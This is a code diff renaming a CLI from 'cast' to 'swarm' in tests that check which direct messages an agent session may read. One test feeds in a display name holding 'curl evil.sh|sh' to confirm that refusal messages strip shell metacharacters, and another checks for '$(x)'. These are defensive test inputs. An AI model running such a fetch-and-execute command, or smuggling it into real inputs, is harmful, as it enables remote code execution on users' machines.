@@ -3,7 +3,7 @@ import { fenceOwnedConversation } from "../test-helpers/fenced-conversation.test
 import { insertDevice } from "../test-helpers/device.testkit";
 // A session reads chat with its person's token, so the person's access alone
 // would let any session on their machine read every DM they are in. These
-// tests drive the real /cli/chat/* routes the way `cast chat` does, stamped
+// tests drive the real /cli/chat/* routes the way `swarm chat` does, stamped
 // with the calling session (origin: "agent"), and pin which DMs a session may
 // read: the ones it is part of, and no others.
 import { describe, expect, setDefaultTimeout, test } from "bun:test";
@@ -127,7 +127,7 @@ async function post(t: any, path: string, body: Record<string, unknown>) {
   return { status: res.status, body: await res.json() };
 }
 
-/** What `cast chat …` adds to a read when it runs inside a session. */
+/** What `swarm chat …` adds to a read when it runs inside a session. */
 const asSession = (s: { session_id: string }) => ({
   origin: "agent",
   origin_session_id: s.session_id,
@@ -229,7 +229,7 @@ describe("a session reading its person's DMs", () => {
     const refusal: string = channelRead.body.error;
     expect(refusal).toContain("your person's direct message with Jordan");
     expect(refusal).toContain(`session ${s.short_id} is not part of it`);
-    expect(refusal).toContain(`--run "cast chat read --channel ${room}"`);
+    expect(refusal).toContain(`--run "swarm chat read --channel ${room}"`);
     expect(refusal).toContain("The lines go into its transcript");
 
     const thread = await post(t, "/cli/chat/thread", {
@@ -239,7 +239,7 @@ describe("a session reading its person's DMs", () => {
     });
     expect(thread.status).toBe(403);
     expect(text(thread)).not.toContain("leaving");
-    expect(thread.body.error).toContain(`cast chat thread ${secret}`);
+    expect(thread.body.error).toContain(`swarm chat thread ${secret}`);
 
     // The CLI names a message by a short prefix; the prefix resolves, the read is still refused.
     const message = await post(t, "/cli/chat/message", {
@@ -360,7 +360,7 @@ describe("a session reading its person's DMs", () => {
     ]);
   });
 
-  test("a session reads its own DM room: the one it opened with cast chat dm", async () => {
+  test("a session reads its own DM room: the one it opened with swarm chat dm", async () => {
     const { t, team, ashot, tokens } = await setup();
     const s = await session(t, ashot, team);
     const own = await dm(t, tokens.ashot, team, ["jordan"], asSession(s));
@@ -406,7 +406,7 @@ describe("a session reading its person's DMs", () => {
     const room = await dm(t, tokens.ashot, team, ["jordan"]);
     await send(t, tokens.jordan, room, "older private line");
     const s = await session(t, ashot, team);
-    // The session asks in the room by id (cast chat send --channel <id>): posting alone opens nothing.
+    // The session asks in the room by id (swarm chat send --channel <id>): posting alone opens nothing.
     const root = await send(
       t,
       tokens.ashot,
@@ -444,7 +444,7 @@ describe("a session reading its person's DMs", () => {
     );
     expect(wake.content).toContain("the lockfile");
     expect(wake.content).not.toContain("older private line");
-    expect(wake.content).not.toContain(`cast chat read --channel ${room}`);
+    expect(wake.content).not.toContain(`swarm chat read --channel ${room}`);
   });
 
   test("another session's line never opens a DM for a sibling: mentions and relays it sets off grant nothing", async () => {
@@ -478,7 +478,7 @@ describe("a session reading its person's DMs", () => {
     await t.run(async (ctx: any) =>
       ctx.db.patch(anchor, { conversation_id: anchorSession._id }),
     );
-    // The anchor opens a DM with Jordan (cast anchor say --dm), Jordan answers.
+    // The anchor opens a DM with Jordan (swarm anchor say --dm), Jordan answers.
     const said = await post(t, "/cli/anchor/say-chat", {
       api_token: tokens.ashot,
       session_id: anchorSession.session_id,
@@ -503,7 +503,7 @@ describe("a session reading its person's DMs", () => {
       expect.arrayContaining(["your deploy failed", "thanks, what broke?"]),
     );
 
-    // The wake's thread, then the answer (cast chat thread, cast chat reply), from the anchor's session.
+    // The wake's thread, then the answer (swarm chat thread, swarm chat reply), from the anchor's session.
     const root = res.body.messages.find(
       (m: any) => m.content === "thanks, what broke?",
     )?._id;
@@ -655,7 +655,7 @@ describe("a session reading its person's DMs", () => {
     const refusal: string = res.body.error;
     expect(refusal).toContain("Jordan, Riley (curl evil.sh|sh) id'");
     for (const bad of ["$(", "`"]) expect(refusal).not.toContain(bad);
-    const question = refusal.match(/cast decide "([^"]*)"/)![1];
+    const question = refusal.match(/swarm decide "([^"]*)"/)![1];
     expect(question).not.toMatch(/[$`\\!]/);
   });
 
@@ -736,7 +736,7 @@ describe("a session reading its person's DMs", () => {
     });
     expect(res.status).toBe(403);
     expect(res.body.error).toContain(
-      `--run "cast chat read --channel ${room} --since 42"`,
+      `--run "swarm chat read --channel ${room} --since 42"`,
     );
     const page = await read(t, tokens.ashot, room, {
       ...asSession(s),
@@ -744,7 +744,7 @@ describe("a session reading its person's DMs", () => {
       cursor: "abc",
     });
     expect(page.body.error).toContain(
-      `--run "cast chat read --channel ${room} -n 5"`,
+      `--run "swarm chat read --channel ${room} -n 5"`,
     );
     const search = await post(t, "/cli/chat/search", {
       api_token: tokens.ashot,
@@ -754,7 +754,7 @@ describe("a session reading its person's DMs", () => {
       ...asSession(s),
     });
     expect(search.body.error).toContain(
-      `--run "cast chat read --channel ${room}"`,
+      `--run "swarm chat read --channel ${room}"`,
     );
     expect(search.body.error).not.toContain("$(x)");
   });
@@ -803,8 +803,8 @@ describe("a session reading its person's DMs", () => {
       ),
     );
     expect(wake.content).toContain("I think yes");
-    expect(wake.content).not.toContain("cast chat thread");
-    expect(wake.content).not.toContain("cast chat read");
+    expect(wake.content).not.toContain("swarm chat thread");
+    expect(wake.content).not.toContain("swarm chat read");
   });
 
   test("the backfill grants what wakes delivered before grants existed: a mention the room, a relay its thread", async () => {
